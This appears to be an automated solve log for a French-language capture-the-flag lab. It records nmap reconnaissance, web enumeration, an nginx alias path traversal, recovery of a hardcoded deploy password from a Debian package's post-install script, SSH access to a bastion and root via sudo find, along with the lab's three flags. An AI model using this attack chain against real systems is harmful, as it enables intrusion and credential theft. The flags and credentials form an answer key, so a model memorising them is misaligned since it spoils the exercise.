@@ -1,0 +1,168 @@
+>> Reconnaissance reseau (nmap)
+[*] Hotes actifs dans 10.10.100.0/24
+Starting Nmap 7.93 ( https://nmap.org ) at 2026-12-01 22:58 UTC
+Nmap scan report for 10.10.100.1
+Host is up (0.0011s latency).
+Nmap scan report for 10.10.100.10
+Host is up (0.0015s latency).
+Nmap scan report for bastion.ctf.local (10.10.100.20)
+Host is up (0.0013s latency).
+Nmap scan report for apt.ctf.local (10.10.100.30)
+Host is up (0.00019s latency).
+Nmap done: 256 IP addresses (4 hosts up) scanned in 17.38 seconds
+[*] Ports et versions des cibles
+Starting Nmap 7.93 ( https://nmap.org ) at 2026-12-01 22:58 UTC
+Nmap scan report for apt.ctf.local (10.10.100.30)
+Host is up (0.000013s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT    STATE SERVICE  VERSION
+80/tcp  open  http
+443/tcp open  ssl/http nginx 1.22.1
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port80-TCP:V=7.93%I=7%D=12/1%Time=6B0F5130%P=x86_64-pc-linux-gnu%r(GetR
+SF:equest,5D,"HTTP/1\.1\x20301\x20Moved\x20Permanently\r\ncontent-length:\
+SF:x200\r\nlocation:\x20https:///\r\nconnection:\x20close\r\n\r\n")%r(HTTP
+SF:Options,5D,"HTTP/1\.1\x20301\x20Moved\x20Permanently\r\ncontent-length:
+SF:\x200\r\nlocation:\x20https:///\r\nconnection:\x20close\r\n\r\n")%r(RTS
+SF:PRequest,CF,"HTTP/1\.1\x20400\x20Bad\x20request\r\nContent-length:\x209
+SF:0\r\nCache-Control:\x20no-cache\r\nConnection:\x20close\r\nContent-Type
+SF::\x20text/html\r\n\r\n<html><body><h1>400\x20Bad\x20request</h1>\nYour\
+SF:x20browser\x20sent\x20an\x20invalid\x20request\.\n</body></html>\n")%r(
+SF:X11Probe,CF,"HTTP/1\.1\x20400\x20Bad\x20request\r\nContent-length:\x209
+SF:0\r\nCache-Control:\x20no-cache\r\nConnection:\x20close\r\nContent-Type
+SF::\x20text/html\r\n\r\n<html><body><h1>400\x20Bad\x20request</h1>\nYour\
+SF:x20browser\x20sent\x20an\x20invalid\x20request\.\n</body></html>\n")%r(
+SF:FourOhFourRequest,80,"HTTP/1\.1\x20301\x20Moved\x20Permanently\r\nconte
+SF:nt-length:\x200\r\nlocation:\x20https:///nice%20ports%2C/Tri%6Eity\.txt
+SF:%2ebak\r\nconnection:\x20close\r\n\r\n")%r(RPCCheck,CF,"HTTP/1\.1\x2040
+SF:0\x20Bad\x20request\r\nContent-length:\x2090\r\nCache-Control:\x20no-ca
+SF:che\r\nConnection:\x20close\r\nContent-Type:\x20text/html\r\n\r\n<html>
+SF:<body><h1>400\x20Bad\x20request</h1>\nYour\x20browser\x20sent\x20an\x20
+SF:invalid\x20request\.\n</body></html>\n")%r(DNSVersionBindReqTCP,CF,"HTT
+SF:P/1\.1\x20400\x20Bad\x20request\r\nContent-length:\x2090\r\nCache-Contr
+SF:ol:\x20no-cache\r\nConnection:\x20close\r\nContent-Type:\x20text/html\r
+SF:\n\r\n<html><body><h1>400\x20Bad\x20request</h1>\nYour\x20browser\x20se
+SF:nt\x20an\x20invalid\x20request\.\n</body></html>\n")%r(DNSStatusRequest
+SF:TCP,CF,"HTTP/1\.1\x20400\x20Bad\x20request\r\nContent-length:\x2090\r\n
+SF:Cache-Control:\x20no-cache\r\nConnection:\x20close\r\nContent-Type:\x20
+SF:text/html\r\n\r\n<html><body><h1>400\x20Bad\x20request</h1>\nYour\x20br
+SF:owser\x20sent\x20an\x20invalid\x20request\.\n</body></html>\n")%r(Help,
+SF:CF,"HTTP/1\.1\x20400\x20Bad\x20request\r\nContent-length:\x2090\r\nCach
+SF:e-Control:\x20no-cache\r\nConnection:\x20close\r\nContent-Type:\x20text
+SF:/html\r\n\r\n<html><body><h1>400\x20Bad\x20request</h1>\nYour\x20browse
+SF:r\x20sent\x20an\x20invalid\x20request\.\n</body></html>\n");
+
+Nmap scan report for bastion.ctf.local (10.10.100.20)
+Host is up (0.000013s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 9.6 (protocol 2.0)
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 2 IP addresses (2 hosts up) scanned in 15.67 seconds
+[*] Noms servis par le certificat TLS du load balancer
+| Subject Alternative Name: DNS:apt.ctf.local, DNS:grafana.ctf.local
+[+] Cibles : 10.10.100.30 (HAProxy 80/443 : apt.ctf.local, grafana.ctf.local), bastion 10.10.100.20 (22/tcp)
+
+>> Enumeration de https://apt.ctf.local
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <title>Depot interne - apt.ctf.local</title>
+</head>
+<body>
+  <h1>Depot de paquets interne</h1>
+  <p>Ce serveur heberge le depot Debian de l'infrastructure.</p>
+  <ul>
+    <li><a href="/debian/">/debian/</a> - depot apt</li>
+    <li><a href="/files/">/files/</a> - fichiers partages de l'equipe</li>
+  </ul>
+  <p>Configuration d'un poste :</p>
+  <pre>
+curl -fsSL https://apt.ctf.local/debian/ctf-archive-keyring.gpg -o /etc/apt/keyrings/ctf.gpg
+echo "deb [signed-by=/etc/apt/keyrings/ctf.gpg] https://apt.ctf.local/debian bookworm main" \
+  > /etc/apt/sources.list.d/ctf.list
+apt update &amp;&amp; apt install apt-helper
+  </pre>
+  <p>Acces reserve a l'equipe d'exploitation.</p>
+</body>
+</html>
+[*] Enumeration des repertoires
+/index.html           (Status: 200) [Size: 763]
+/debian               (Status: 301) [Size: 169] [--> http://apt.ctf.local/debian/]
+/files                (Status: 301) [Size: 169] [--> http://apt.ctf.local/files/]
+[*] Depot apt /debian/
+<html>
+<head><title>Index of /debian/</title></head>
+<body>
+<h1>Index of /debian/</h1><hr><pre><a href="../">../</a>
+<a href="dists/">dists/</a>                                             01-Dec-2026 22:28                   -
+<a href="pool/">pool/</a>                                              01-Dec-2026 22:28                   -
+<a href="ctf-archive-keyring.asc">ctf-archive-keyring.asc</a>                            01-Dec-2026 22:28                 392
+<a href="ctf-archive-keyring.gpg">ctf-archive-keyring.gpg</a>                            01-Dec-2026 22:28                 230
+</pre><hr></body>
+</html>
+[*] Partage /files/
+<html>
+<head><title>Index of /files/</title></head>
+<body>
+<h1>Index of /files/</h1><hr><pre><a href="../">../</a>
+<a href="notes.txt">notes.txt</a>                                          01-Dec-2026 22:21                 291
+</pre><hr></body>
+</html>
+Notes de l'equipe d'exploitation
+================================
+
+- Pensez a ne plus stocker de secrets dans le dossier de l'equipe.
+- Les anciens identifiants ont ete deplaces dans un dossier "secret" a cote du partage.
+- Mettre a jour apt-helper depuis le depot apt.ctf.local (/debian/).
+[*] https://grafana.ctf.local depuis le VLAN users : HTTP 403 (reserve au VLAN admin)
+[+] Pistes : paquet apt-helper dans le depot, dossier secret voisin de /files/.
+
+>> Path traversal via l'alias nginx (a travers HAProxy)
+# Fichier interne de l'equipe de deploiement - NE PAS EXPOSER
+
+flag{gl4ce_alias_tr4versal_dmz}
+
+service  : deploiement automatique des paquets
+hote     : 10.10.100.20   (bastion, VLAN DMZ)
+port     : 22
+user     : deploy
+password : retire de ce fichier, il est desormais embarque dans le paquet
+           apt-helper du depot apt.ctf.local (script de post-installation)
+[FLAG] Flag 1 (web) : flag{gl4ce_alias_tr4versal_dmz}
+
+>> Recuperation de apt-helper par le depot apt (signe)
+W: Failed to fetch http://deb.debian.org/debian/dists/bookworm/InRelease  Temporary failure resolving 'deb.debian.org'
+W: Failed to fetch http://deb.debian.org/debian/dists/bookworm-updates/InRelease  Temporary failure resolving 'deb.debian.org'
+W: Failed to fetch http://deb.debian.org/debian-security/dists/bookworm-security/InRelease  Temporary failure resolving 'deb.debian.org'
+W: Some index files failed to download. They have been ignored, or old ones used instead.
+apt-helper:
+  Installed: (none)
+  Candidate: 1.0
+  Version table:
+     1.0 500
+        500 https://apt.ctf.local/debian bookworm/main amd64 Packages
+
+>> Analyse du paquet apt-helper_1.0_all.deb
+#!/bin/sh
+set -e
+
+# Compte de service utilise pour pousser les paquets vers le bastion 10.10.100.20.
+DEPLOY_USER="deploy"
+DEPLOY_PASS="S3rv1ceD3ploy2026"
+
+id "$DEPLOY_USER" >/dev/null 2>&1 || useradd -m -s /bin/sh "$DEPLOY_USER" || true
+echo "${DEPLOY_USER}:${DEPLOY_PASS}" | chpasswd || true
+
+exit 0
+[+] Identifiants bastion : deploy / S3rv1ceD3ploy2026
+
+>> Connexion SSH au bastion 10.10.100.20 (deploy)
+[FLAG] Flag 2 (bastion) : flag{feu_ssh_creds_fuit3es}
+
+>> Elevation de privileges via sudo find
+[FLAG] Flag 3 (root) : flag{guerrier_r00t_sud0_sans_mdp}
+
+[+] Chaine complete : flag{gl4ce_alias_tr4versal_dmz} flag{feu_ssh_creds_fuit3es} flag{guerrier_r00t_sud0_sans_mdp}
